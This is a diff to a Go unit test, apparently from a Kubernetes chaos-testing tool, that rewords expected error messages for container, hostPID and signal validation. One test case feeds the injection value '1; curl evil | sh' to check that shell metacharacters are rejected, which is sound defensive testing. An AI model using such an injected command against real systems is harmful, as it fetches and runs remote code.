@@ -38,19 +38,19 @@ func Test_Prepare(t *testing.T) {
 			name:                 "should fail if pod does not have container in spec",
 			podSpecContainerName: "other",
 			configContainer:      "example",
-			wantErr:              "Container example not found in pod specification checkout-xyz1234",
+			wantErr:              "Container example not found in Pod specification checkout-xyz1234",
 		},
 		{
 			name:                 "should fail if pod has hostPID enabled",
 			podSpecContainerName: "example",
 			podSpecHostPID:       true,
-			wantErr:              "Pod checkout-xyz1234 in namespace shop has hostPID enabled. This is not yet supported",
+			wantErr:              "Pods with hostPID aren't supported: Pod checkout-xyz1234 in namespace shop has hostPID enabled.",
 		},
 		{
 			name:                 "should reject a signal containing shell metacharacters",
 			podSpecContainerName: "example",
 			configSignal:         "1; curl evil | sh",
-			wantErr:              `Invalid signal "1; curl evil | sh". Expected a signal number (e.g. 15) or name (e.g. SIGTERM).`,
+			wantErr:              `Invalid signal "1; curl evil | sh": Expected a signal number (e.g. 15) or name (e.g. SIGTERM).`,
 		},
 		{
 			name:                 "should return state for all container",
@@ -81,7 +81,7 @@ func Test_Prepare(t *testing.T) {
 			name:                 "should reject signal " + signal,
 			podSpecContainerName: "example",
 			configSignal:         signal,
-			wantErr:              fmt.Sprintf("Signal %q is not allowed. SIGKILL and SIGSTOP cannot be used for this attack.", signal),
+			wantErr:              fmt.Sprintf("Signal %q is not allowed: SIGKILL and SIGSTOP cannot be used for this attack.", signal),
 		})
 	}
 
